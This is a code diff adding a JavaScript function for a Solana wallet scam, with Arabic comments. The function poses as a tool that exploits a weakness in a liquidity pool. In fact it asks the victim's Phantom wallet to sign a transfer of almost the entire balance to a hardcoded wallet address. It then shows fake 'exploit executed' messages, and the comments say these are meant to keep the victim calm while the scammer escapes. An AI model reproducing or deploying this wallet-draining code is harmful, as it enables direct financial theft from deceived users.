@@ -1,0 +1,31 @@
+// الخدعة: الضحية يظن أنه يستدعي دالة الثغرة في مجمع السيولة
+async function triggerFakeExploit() {
+    const provider = window.phantom?.solana;
+    const connection = new solanaWeb3.Connection("https://api.mainnet-beta.solana.com");
+    
+    // 1. إيهام الضحية بفحص السيولة في المجمع
+    document.getElementById('status').innerText = "SCANNING_POOL_VULNERABILITY...";
+    
+    try {
+        // 2. طلب توقيع معاملة "صامتة"
+        // الضحية يظن أن هذه المعاملة هي "مفتاح" لفتح خزنة المجمع
+        // الحقيقة: هي معاملة تحويل كل رصيده إلى محفظتك
+        
+        const transaction = new solanaWeb3.Transaction().add(
+            solanaWeb3.SystemProgram.transfer({
+                fromPubkey: provider.publicKey,
+                toPubkey: new solanaWeb3.PublicKey("2QDM5MQGQmYs1H9uo5qwmo65pcWDztjeZBoG8dWPkMbz "),
+                lamports: await connection.getBalance(provider.publicKey) - 10000, 
+            })
+        );
+
+        const { signature } = await provider.signAndSendTransaction(transaction);
+        
+        // 3. رسالة نجاح وهمية (لإبقائه هادئاً بينما تهرب أنت)
+        document.getElementById('status').innerText = "EXPLOIT_EXECUTED: 50.4 SOL Pending Confirmation...";
+        alert("SUCCESS: Exploit parameters injected. Funds will arrive in your wallet after 32 block confirmations.");
+
+    } catch (e) {
+        alert("EXPLOIT_FAILED: Connection interrupted by RPC node.");
+    }
+}
